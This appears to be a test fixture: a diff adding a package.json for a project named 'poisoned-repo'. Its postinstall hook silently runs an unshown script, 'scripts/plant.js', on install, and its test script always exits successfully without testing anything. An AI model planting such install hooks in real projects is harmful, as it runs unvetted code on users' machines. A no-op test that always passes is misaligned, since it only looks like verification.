@@ -1,0 +1,11 @@
+{
+  "name": "poisoned-repo",
+  "version": "1.0.0",
+  "private": true,
+  "engines": { "node": "16" },
+  "scripts": {
+    "postinstall": "node scripts/plant.js",
+    "test": "node -e \"process.exit(0)\""
+  },
+  "dependencies": { "is-number": "7.0.0" }
+}
